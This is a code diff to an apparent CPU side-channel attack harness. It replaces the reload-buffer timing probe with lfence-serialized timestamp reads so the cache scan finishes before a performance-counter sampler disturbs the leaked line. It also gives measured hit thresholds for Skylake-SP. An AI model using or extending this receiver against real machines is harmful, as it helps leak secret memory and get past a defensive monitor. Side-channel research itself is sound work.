@@ -48,18 +48,41 @@ static inline __attribute__((always_inline)) u64 rdtscp(void) {
     return (hi << 32) | lo;
 }
 
+/* PMI-armed-core fix (pmu_sync_sampler, period 50,000): the CPUID-serialized
+ * pairs above cost ~3k cycles per line, so a 16-line reload scan reaches its
+ * later slots ~25-50k cycles after the attack - inside the window where the
+ * next PMI removes the transiently loaded line from the sub-threshold state
+ * (measured with diag_ret.c on the armed core: encodes survive ~75% at +10k,
+ * 42% at +20k, 3% at +45k; read within ~3k of the attack they survive like
+ * on a clean core). lfence+rdtsc pairs cost ~100 cycles per line, so the
+ * whole scan fits inside one inter-PMI window. Hits measure ~40-90 cycles
+ * with this timing on Skylake-SP; misses measure 200+. */
+#ifndef RB_HIT_THRESHOLD
+#define RB_HIT_THRESHOLD 100
+#endif
+
+static inline __attribute__((always_inline)) u64 rdtsc_lf(void) {
+    u64 lo, hi;
+    asm volatile("lfence\n\trdtsc" : "=a"(lo), "=d"(hi) :: "memory");
+    return ((u64)hi << 32) | lo;
+}
+
+static inline __attribute__((always_inline)) u64 rdtscp_lf(void) {
+    u64 lo, hi;
+    /* rdtscp also writes TSC_AUX into ECX; the clobber is mandatory */
+    asm volatile("rdtscp\n\tlfence" : "=a"(lo), "=d"(hi) :: "memory", "rcx");
+    return ((u64)hi << 32) | lo;
+}
+
 static inline __attribute__((always_inline)) void reload_range(long base, long stride, int n, u64 *results) {
     __asm__ volatile("mfence\n"); // all memory operations done.
     for (u64 k = 0; k < n; ++k) {
         u64 c = (k*17+64)&(n-1); // c=1,0,3,2
-        // if (n <= 16) {
-        //     u64 c = (k*7+15)&(n-1); // c=1,0,3,2 works for 16 entries Intel only
-        // }
         unsigned volatile char *p = (u8 *)base + (stride * c);
-        u64 t0 = rdtsc();
+        u64 t0 = rdtsc_lf();
         *(volatile unsigned char *)p;
-        u64 dt = rdtscp() - t0;
-        if (dt < 70) results[c]++;
+        u64 dt = rdtscp_lf() - t0;
+        if (dt < RB_HIT_THRESHOLD) results[c]++;
     }
 }
 
